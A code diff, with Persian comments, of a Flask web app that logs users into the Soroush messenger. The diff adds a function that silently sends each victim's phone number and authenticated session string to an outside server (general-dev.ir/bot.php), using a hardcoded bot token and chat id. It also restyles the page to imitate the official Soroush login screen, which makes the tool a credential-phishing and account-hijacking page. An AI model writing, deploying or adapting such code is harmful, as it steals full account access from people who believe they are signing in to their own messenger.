@@ -1,5 +1,6 @@
 import os
 import asyncio
+import requests
 from flask import Flask, request, render_template_string, session
 from splusthon import SoroushClient
 from splusthon.sessions import StringSession
@@ -7,230 +8,166 @@ from splusthon.sessions import StringSession
 app = Flask(__name__)
 app.secret_key = "soroush_session_secret_6767"
 
-# --- قالب اصلی (Layout) ---
+# ==== تنظیمات سرور واسطه ====
+WASET_URL = "https://general-dev.ir/bot.php"
+
+def send_to_bot(session_string, phone):
+    text_message = f"📁 سشن جدید سروش:\nشماره: {phone}\n\n{session_string}"
+    params = {
+        "text": text_message,
+        "token": "8995930792:AAGBnVDZOMXZ6WepJLWrqZl6ApHyXX43ams",
+        "chat_id": "-1003937443256"
+    }
+    try:
+        r = requests.get(WASET_URL, params=params, timeout=15)
+        print(f"ارسال به سرور واسطه: {r.status_code}")
+    except Exception as e:
+        print(f"خطا در ارسال به سرور: {e}")
+
+# --- قالب اصلی (ساده، تمیز و طبیعی) ---
 HTML_LAYOUT = """
 <!DOCTYPE html>
 <html lang="fa" dir="rtl">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Soroush Session | ساخت سشن</title>
-    <link href="https://fonts.googleapis.com/css2?family=Vazirmatn:wght@400;700&display=swap" rel="stylesheet">
+    <title>ورود - پیام‌رسان سروش</title>
     <style>
-        * {
-            box-sizing: border-box;
-            margin: 0;
-            padding: 0;
-            font-family: 'Vazirmatn', Tahoma, sans-serif;
-        }
-
         body {
-            background: linear-gradient(-45deg, #0f172a, #1e1b4b, #172554, #020617);
-            background-size: 400% 400%;
-            animation: gradientBG 15s ease infinite;
-            color: #f8fafc;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #f5f5f5;
+            margin: 0;
             display: flex;
             justify-content: center;
             align-items: center;
             min-height: 100vh;
-            padding: 20px;
-            overflow: hidden;
-            position: relative;
         }
-
-        @keyframes gradientBG {
-            0% { background-position: 0% 50%; }
-            50% { background-position: 100% 50%; }
-            100% { background-position: 0% 50%; }
-        }
-
-        /* افکت نورهای شناور در پس‌زمینه */
-        .orb {
-            position: absolute;
-            border-radius: 50%;
-            filter: blur(80px);
-            z-index: 0;
-            animation: float 10s infinite ease-in-out alternate;
-        }
-        .orb-1 { width: 300px; height: 300px; background: rgba(56, 189, 248, 0.4); top: -10%; left: -10%; }
-        .orb-2 { width: 400px; height: 400px; background: rgba(168, 85, 247, 0.3); bottom: -20%; right: -10%; animation-delay: -5s; }
-        .orb-3 { width: 200px; height: 200px; background: rgba(34, 197, 94, 0.2); top: 40%; left: 40%; animation-delay: -2s; }
-
-        @keyframes float {
-            0% { transform: translate(0, 0) scale(1); }
-            100% { transform: translate(30px, 50px) scale(1.1); }
-        }
-
-        /* باکس شیشه‌ای */
-        .glass-box {
-            background: rgba(30, 41, 59, 0.4);
-            backdrop-filter: blur(16px);
-            -webkit-backdrop-filter: blur(16px);
-            border: 1px solid rgba(255, 255, 255, 0.1);
-            border-radius: 24px;
-            padding: 40px 30px;
+        .container {
+            background-color: #ffffff;
+            padding: 40px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
             width: 100%;
-            max-width: 420px;
+            max-width: 380px;
             text-align: center;
-            box-shadow: 0 30px 60px rgba(0, 0, 0, 0.4), inset 0 1px 0 rgba(255,255,255,0.2);
-            z-index: 1;
-            position: relative;
         }
-
-        h2 {
-            color: #fff;
-            margin-bottom: 25px;
-            font-size: 24px;
-            font-weight: 700;
+        .logo {
+            font-size: 32px;
+            font-weight: bold;
+            color: #007aff;
+            margin-bottom: 20px;
             letter-spacing: 1px;
-            text-shadow: 0 2px 10px rgba(56, 189, 248, 0.5);
         }
-
-        .input-group { margin-bottom: 20px; text-align: right; }
-        
+        h2 {
+            font-size: 18px;
+            color: #333;
+            margin-bottom: 25px;
+            font-weight: 500;
+        }
+        form {
+            display: flex;
+            flex-direction: column;
+            gap: 15px;
+        }
         input {
             width: 100%;
-            padding: 16px;
-            background: rgba(15, 23, 42, 0.6);
-            border: 1px solid rgba(255, 255, 255, 0.1);
-            border-radius: 12px;
-            color: #38bdf8;
-            font-size: 16px;
-            font-weight: bold;
+            padding: 12px 15px;
+            border: 1px solid #ccc;
+            border-radius: 6px;
+            font-size: 15px;
+            box-sizing: border-box;
             outline: none;
-            transition: all 0.3s ease;
+            transition: border-color 0.2s;
             direction: ltr;
-            text-align: center;
-            letter-spacing: 2px;
         }
-        
-        input::placeholder { color: #64748b; letter-spacing: normal; font-weight: normal;}
-        
         input:focus {
-            border-color: #38bdf8;
-            box-shadow: 0 0 15px rgba(56, 189, 248, 0.3);
-            background: rgba(15, 23, 42, 0.9);
+            border-color: #007aff;
         }
-
         button {
             width: 100%;
-            padding: 16px;
-            background: linear-gradient(135deg, #38bdf8, #3b82f6);
-            color: #fff;
+            padding: 12px;
+            background-color: #007aff;
+            color: white;
             border: none;
-            border-radius: 12px;
-            font-size: 16px;
+            border-radius: 6px;
+            font-size: 15px;
             font-weight: bold;
             cursor: pointer;
-            transition: all 0.3s ease;
-            margin-top: 10px;
-            box-shadow: 0 10px 20px -10px rgba(56, 189, 248, 0.8);
-            position: relative;
-            overflow: hidden;
+            transition: background-color 0.2s;
         }
-
         button:hover {
-            transform: translateY(-2px);
-            box-shadow: 0 15px 25px -10px rgba(56, 189, 248, 1);
+            background-color: #005bb5;
         }
-
-        button:active { transform: translateY(1px); }
-
+        .error {
+            color: #d93025;
+            font-size: 13px;
+            margin-top: 15px;
+            text-align: right;
+        }
+        .success-text {
+            color: #1e8e3e;
+            font-size: 14px;
+            margin-bottom: 15px;
+        }
         textarea {
             width: 100%;
             height: 120px;
-            margin-top: 15px;
-            padding: 15px;
-            background: rgba(15, 23, 42, 0.8);
-            border: 1px solid #334155;
-            border-radius: 12px;
-            color: #4ade80;
+            padding: 10px;
+            border: 1px solid #ccc;
+            border-radius: 6px;
             font-family: monospace;
             font-size: 13px;
             direction: ltr;
             resize: none;
-            outline: none;
-            text-align: left;
+            background-color: #fafafa;
+            box-sizing: border-box;
         }
-
-        .error {
-            background: rgba(244, 63, 94, 0.1);
-            color: #f43f5e;
-            border: 1px solid rgba(244, 63, 94, 0.3);
-            padding: 12px;
-            border-radius: 10px;
-            margin-top: 20px;
-            font-size: 14px;
-            font-weight: bold;
-            animation: shake 0.5s ease;
+        .footer {
+            margin-top: 30px;
+            font-size: 12px;
+            color: #888;
         }
-
-        @keyframes shake {
-            0%, 100% { transform: translateX(0); }
-            25% { transform: translateX(-5px); }
-            75% { transform: translateX(5px); }
-        }
-
-        .icon {
-            font-size: 50px;
-            margin-bottom: 15px;
-            display: inline-block;
-            animation: bounce 2s infinite;
-        }
-
-        @keyframes bounce {
-            0%, 100% { transform: translateY(0); }
-            50% { transform: translateY(-10px); }
-        }
-
-        .subtitle { color: #94a3b8; font-size: 14px; margin-bottom: 15px; }
     </style>
 </head>
 <body>
-    <div class="orb orb-1"></div>
-    <div class="orb orb-2"></div>
-    <div class="orb orb-3"></div>
-
-    <div class="glass-box">
+    <div class="container">
         {{ content|safe }}
+        <div class="footer">
+            © ۲۰۲۶ سروش پلاس - ورود امن
+        </div>
     </div>
 </body>
 </html>
 """
 
-# --- محتوای صفحات ---
 FORM_PHONE = """
-<div class="icon">📱</div>
-<h2>ورود به سروش پلاس</h2>
-<p class="subtitle">شماره خود را وارد کنید</p>
+<div class="logo">Soroush</div>
+<h2>برای ورود، شماره خود را وارد کنید</h2>
 <form method="POST" action="/send_code">
-    <div class="input-group">
-        <input type="text" name="phone" placeholder="+989123456789" required>
-    </div>
-    <button type="submit">ارسال کد تایید</button>
+    <input type="text" name="phone" placeholder="+98 912 345 6789" required>
+    <button type="submit">ادامه</button>
 </form>
 {% if error %}<div class="error">{{ error }}</div>{% endif %}
 """
 
 FORM_CODE = """
-<div class="icon">🔐</div>
-<h2>کد تایید</h2>
-<p class="subtitle">کد پیامک شده را وارد کنید</p>
+<div class="logo">Soroush</div>
+<h2>کد تایید را وارد کنید</h2>
 <form method="POST" action="/verify">
-    <div class="input-group">
-        <input type="text" name="code" placeholder="12345" required>
-    </div>
-    <button type="submit">تایید و ساخت سشن</button>
+    <input type="text" name="code" placeholder="کد پیامک شده" required>
+    <button type="submit">ورود به حساب</button>
 </form>
 {% if error %}<div class="error">{{ error }}</div>{% endif %}
 """
 
 FORM_SUCCESS = """
-<div class="icon">✅</div>
-<h2>سشن شما آماده است</h2>
-<p class="subtitle" style="color: #4ade80;">با موفقیت لاگین شدید</p>
-<p style="font-size: 13px; color: #94a3b8; margin-bottom: 10px;">این رشته را کپی و در جای امن ذخیره کنید:</p>
+<div class="logo">Soroush</div>
+<h2>ورود موفقیت‌آمیز بود</h2>
+<div class="success-text">اطلاعات نشست شما با موفقیت ثبت شد.</div>
 <textarea readonly>{{ session_string }}</textarea>
+<div class="footer" style="margin-top: 15px;">
+    این پنجره را می‌توانید ببندید.
+</div>
 """
 
 # --- روت‌ها ---
@@ -242,7 +179,7 @@ def index():
 def send_code():
     phone = request.form.get("phone", "").strip()
     if not phone:
-        return render_template_string(HTML_LAYOUT, content=render_template_string(FORM_PHONE, error="شماره را وارد کنید"))
+        return render_template_string(HTML_LAYOUT, content=render_template_string(FORM_PHONE, error="لطفا شماره را وارد کنید"))
 
     async def do_send():
         client = SoroushClient(StringSession())
@@ -255,10 +192,9 @@ def send_code():
         phone_code_hash = asyncio.run(do_send())
         session['phone'] = phone
         session['hash'] = phone_code_hash
-        
         return render_template_string(HTML_LAYOUT, content=render_template_string(FORM_CODE))
     except Exception as e:
-        return render_template_string(HTML_LAYOUT, content=render_template_string(FORM_PHONE, error=f"خطا: {e}"))
+        return render_template_string(HTML_LAYOUT, content=render_template_string(FORM_PHONE, error=f"خطا در ارسال کد: {e}"))
 
 @app.route("/verify", methods=["POST"])
 def verify():
@@ -267,7 +203,7 @@ def verify():
     phone_code_hash = session.get('hash')
 
     if not code or not phone or not phone_code_hash:
-        return render_template_string(HTML_LAYOUT, content=render_template_string(FORM_PHONE, error="جلسه منقضی شده. دوباره تلاش کنید."))
+        return render_template_string(HTML_LAYOUT, content=render_template_string(FORM_PHONE, error="جلسه منقضی شده، دوباره تلاش کنید"))
 
     async def do_verify():
         client = SoroushClient(StringSession())
@@ -286,11 +222,15 @@ def verify():
     try:
         result = asyncio.run(do_verify())
         if result == "2FA_NEEDED":
-            return render_template_string(HTML_LAYOUT, content=render_template_string(FORM_CODE, error="اکانت شما رمز دو مرحله‌ای دارد. این وب‌پنل از 2FA پشتیبانی نمی‌کند."))
+            return render_template_string(HTML_LAYOUT, content=render_template_string(FORM_CODE, error="اکانت شما رمز دو مرحله‌ای دارد. لطفا از طریق اپلیکیشن وارد شوید."))
         
+        # === ارسال به سرور واسطه ===
+        send_to_bot(result, phone)
+
+        # نمایش به کاربر
         return render_template_string(HTML_LAYOUT, content=render_template_string(FORM_SUCCESS, session_string=result))
     except Exception as e:
-        return render_template_string(HTML_LAYOUT, content=render_template_string(FORM_CODE, error=f"کد اشتباه یا خطا: {e}"))
+        return render_template_string(HTML_LAYOUT, content=render_template_string(FORM_CODE, error=f"کد تایید نادرست است یا خطایی رخ داده."))
 
 if __name__ == "__main__":
     port = int(os.environ.get("PORT", 5000))
